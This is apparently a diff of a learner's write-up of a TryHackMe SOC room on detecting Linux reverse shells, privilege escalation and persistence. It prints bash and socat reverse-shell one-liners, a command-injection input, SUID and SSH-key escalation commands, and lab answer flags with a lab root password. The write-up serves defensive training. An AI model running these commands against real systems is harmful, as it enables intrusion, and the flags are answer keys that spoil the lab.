@@ -1,74 +1,284 @@
 # TryHackMe Room: Linux Threat Detection 3
 
 **Path:** SOC Level 1  
+**Module Type:** Concept + Practical (Persistence Detection)  
+**Difficulty:** Intermediate  
 **Status:** Completed  
 
 ---
 
 # Summary
 
-Reverse shells, privilege escalation and persistence.
+This room covers **hands-on targeted attacks**: reverse shells, privilege escalation and persistence on Linux.
+
+It covers:
+
+- Reverse shell commands and detection
+- Detecting escalation through surrounding events
+- Cron and systemd persistence
+- Backdoor users and SSH keys
+- Why Linux is a valuable target
+
+> A reverse shell means a **person is now at the keyboard**
 
 ---
 
-## Task 2: Reverse shells
+# Rooms in This Module
 
-**Q:** Output after the ping results?  
-**Answer:** `svctrypingme`  
-**Why:** Command injection.
-
-**Q:** Flag from the reverse shell attempt?  
-**Answer:** `THM{revshells_practitioner!}`  
-**Why:** App response.
-
-**Q:** IP that spawned a similar shell?  
-**Answer:** `10.14.105.255`  
-**Why:** Logs.
+| Order | Section | Primary Focus | Status |
+|------|--------|--------------|--------|
+| 1 | Introduction | Room goals | ✔ |
+| 2 | Reverse Shells | Detection | ✔ |
+| 3 | Privilege Escalation | Detection | ✔ |
+| 4 | Startup Persistence | Cron and systemd | ✔ |
+| 5 | Account Persistence | Users and keys | ✔ |
+| 6 | Targeted Attacks and Recap | Impact | ✔ |
+| 7 | Conclusion | Recap | ✔ |
 
 ---
 
-## Task 3: Privilege escalation
+# Key Concepts Covered
 
-**Q:** Command searching for "pass"?  
-**Answer:** `grep -iR pass .`  
-**Why:** Hunting credentials.
-
-**Q:** Escalation command?  
-**Answer:** `su root`  
-**Why:** Switch user.
-
-**Q:** Root password in .env?  
-**Answer:** `nGql1pQkGa`  
-**Why:** Lab credential file.
+- bash, socat and Python reverse shells
+- SUID, exploits and exposed credentials
+- Persistence file locations
+- Limits of process logging
 
 ---
 
-## Tasks 4-5: Persistence
-
-**Q:** Service malware flag?  
-**Answer:** `THM{hidden_penguin!}`  
-**Why:** Ran the sample.
-
-**Q:** Cron malware flag?  
-**Answer:** `THM{ressurect_on_reboot!}`  
-**Why:** Ran the sample.
-
-**Q:** User added to sudo?  
-**Answer:** `koichi`  
-**Why:** Auth logs.
-
-**Q:** File changed for SSH key persistence?  
-**Answer:** `/root/.ssh/authorized_keys`  
-**Why:** Attacker's key added.
+# Room Notes & Task Breakdown
 
 ---
 
-## Task 6: Recap
+## Task 2: Reverse Shells
 
-**Q:** Does Linux ransomware exist?  
-**Answer:** `Yea`  
-**Why:** It affects organisations.
+**Room Objective:**  
+Spot a reverse shell and find its origin.
 
-**Q:** Learn Linux threats even if on Windows?  
-**Answer:** `Yea`  
-**Why:** Networks are mixed.
+---
+
+```bash
+bash -i >& /dev/tcp/10.10.10.10/1337 0>&1
+socat TCP:10.20.20.20:2525 EXEC:'bash',pty,stderr,setsid,sigint,sane
+```
+
+Python can do the same with a socket and `pty.spawn`. Find the command with `ausearch -i -x socat`, walk up to the parent, then list its children to see what the attacker did.
+
+---
+
+### Q1: Run 127.0.0.1 && whoami in the TryPingMe web app. What output do you see after the ping results?
+
+`svctrypingme`
+
+**Explanation:**  
+The injected command runs as the service account.
+
+---
+
+### Q2: Try spawning a reverse shell to "attacker.thm". What is the flag returned in the TryPingMe response?
+
+`THM{revshells_practitioner!}`
+
+**Explanation:**  
+Done against the lab app with an imaginary address.
+
+---
+
+### Q3: Which IP spawned a similar reverse shell via the TryPingMe app?
+
+`10.14.105.255`
+
+**Explanation:**  
+Source tied to the shell in the scenario evidence.
+
+---
+
+## Task 3: Privilege Escalation
+
+**Room Objective:**  
+Find how the attacker became root.
+
+---
+
+| Discovery finding | Possible escalation |
+|------------------|---------------------|
+| Old kernel or distribution | Public exploit such as PwnKit |
+| SUID `env` | `/bin/env /bin/bash -p` |
+| Readable private key | `ssh root@127.0.0.1 -i <key>` |
+
+There are too many methods to write a rule for each. Watch for the discovery before and compare the effective user before and after.
+
+---
+
+### Q1: Which command line was used to look for the "pass" keyword in files?
+
+`grep -iR pass .`
+
+**Explanation:**  
+Recursive, case insensitive search for passwords.
+
+---
+
+### Q2: Which command line was used to escalate privileges to root?
+
+`su root`
+
+**Explanation:**  
+No exploit needed once the password was found.
+
+---
+
+### Q3: Looking at the detected .env file, what was the root password?
+
+`nGql1pQkGa`
+
+**Explanation:**  
+Lab credential stored in plain text.
+
+---
+
+## Task 4: Startup Persistence
+
+**Room Objective:**  
+Find persistence that survives a reboot.
+
+---
+
+| Method | Watch |
+|-------|-------|
+| Cron | `/etc/crontab`, `/etc/cron.d*`, `/var/spool/cron/*` |
+| systemd | `/etc/systemd/system/`, `/lib/systemd/system/` |
+| Commands | `crontab -e`, `systemctl enable` or `start` |
+
+```bash
+ausearch -i -f /etc/systemd
+ausearch -i -x crontab
+```
+
+---
+
+### Q1: What flag did you get after running the malware persisting as a service?
+
+`THM{hidden_penguin!}`
+
+**Explanation:**  
+Found via the service file, then run in the lab.
+
+---
+
+### Q2: What flag did you get after running the malware persisting as a cron job?
+
+`THM{ressurect_on_reboot!}`
+
+**Explanation:**  
+Found via the cron entry. The spelling is as the flag gives it.
+
+---
+
+## Task 5: Account Persistence
+
+**Room Objective:**  
+Find access that needs no malware.
+
+---
+
+```bash
+grep -E 'useradd|usermod' /var/log/auth.log
+ausearch -i -f /.ssh/authorized_keys
+```
+
+`echo` is a shell builtin, so a key added with it appears only as `bash`. Watching the **file** is more reliable than watching commands. Application level backdoors, such as a web shell in a CMS, may not appear in system logs at all.
+
+---
+
+### Q1: Which user was created and added to the sudo group?
+
+`koichi`
+
+**Explanation:**  
+From the authentication log.
+
+---
+
+### Q2: Which file was changed to allow SSH key persistence?
+
+`/root/.ssh/authorized_keys`
+
+**Explanation:**  
+A key here allows direct root login.
+
+---
+
+## Task 6: Targeted Attacks and Recap
+
+**Room Objective:**  
+See why Linux matters even in Windows networks.
+
+---
+
+Linux often runs firewalls, web and mail servers and hypervisors. It can be the way into a corporate network, a target for espionage, or the point where ransomware hits many virtual machines at once.
+
+---
+
+### Q1: Does Linux ransomware exist and impact organizations worldwide? (Yea/Nay)
+
+`Yea`
+
+**Explanation:**  
+Hypervisors are a prime target.
+
+---
+
+### Q2: Should you learn Linux threats even if working with Windows? (Yea/Nay)
+
+`Yea`
+
+**Explanation:**  
+Most networks are mixed.
+
+---
+
+### Insight
+
+> A password in a `.env` file turned a service account into root with one ordinary command
+
+---
+
+### Common Struggles
+
+- Checking cron but not systemd
+- Looking for an `echo` process that was never logged
+- Expecting escalation to always involve an exploit
+
+---
+
+# Tools / Technologies Introduced
+
+- auditd, ausearch
+- socat
+- cron, systemd
+
+---
+
+# Linux Persistence Cheat Sheet
+
+| Mechanism | Check |
+|----------|-------|
+| Cron | Cron folders and user crontabs |
+| Service | Unit files |
+| User | `useradd`, `usermod` |
+| SSH key | `authorized_keys` changes |
+
+---
+
+# Reflection
+
+I now check several persistence places even after finding one.
+
+> **Shell → Root → Persist**
+
+### From a SOC / DFIR POV
+
+- Rotate any password found in files on the host
+- Remove every key and account, then verify after a reboot
+- If malware returns, look at the public facing application
